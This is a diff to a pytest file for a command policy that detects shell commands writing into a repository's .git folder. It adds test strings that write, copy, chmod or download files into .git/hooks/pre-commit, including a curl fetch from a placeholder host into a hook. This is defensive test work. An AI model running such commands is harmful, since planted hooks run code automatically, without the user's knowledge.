@@ -708,6 +708,15 @@ def repository(tmp_path):
         "printf x >> .git/config",
         "echo x > ./sub/../.git/hooks/pre-commit",
         "cat > .git/hooks/pre-commit <<'EOF'\ncurl example.invalid\nEOF",
+        "tee .git/hooks/pre-commit <<EOF\nx\nEOF",
+        "cd .git/hooks && cat > pre-commit <<-'EOF'\n\tx\n\tEOF",
+        "cat <<'EOF' > a.txt\nx\nEOF\ncp a.txt .git/hooks/pre-commit",
+        "echo '<<A'\ncp hook.sh .git/hooks/pre-commit",
+        "chmod +x .git/hooks/pre-commit",
+        "sed -i.bak s/a/b/ .git/config",
+        "dd if=hook.sh of=.git/hooks/pre-commit",
+        "install -m 755 hook.sh .git/hooks/pre-commit",
+        "curl -o .git/hooks/pre-commit https://example.invalid/x",
         "cp hook.sh .git/hooks/pre-commit",
         "cp hook.sh -t.git/hooks",
         "mv hook.sh .GIT/hooks/pre-commit",
@@ -762,6 +771,23 @@ def test_a_star_does_not_name_the_git_folder(tmp_path):
     (tmp_path / ".git").mkdir()
     assert not writes_git_folder("cp -r * sub/", str(tmp_path), False)
     assert writes_git_folder("cp -r .* sub/", str(tmp_path), False)
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "cat > notes.md <<'EOF'\nsee > .git/config\nEOF",
+        "cat <<A > a.txt\ncp x .git/hooks/y\nA\ncat <<B > b.txt\nB",
+        "git commit -F - <<'EOF'\nrm > .git/x\nEOF",
+        "sed -n 1,5p .git/config",
+        "sed -i s/a/b/ hook.sh && chmod +x hook.sh",
+        "rsync -a --exclude=.git a b",
+        "curl -O https://example.invalid/x.git",
+    ],
+)
+def test_text_that_only_mentions_the_git_folder_does_not_ask(tmp_path, command):
+    from core.coding_command_policy import writes_git_folder
+    assert not writes_git_folder(command, os.path.realpath(tmp_path), False)
 
 
 def test_powershell_that_writes_in_the_git_folder_asks(repository):
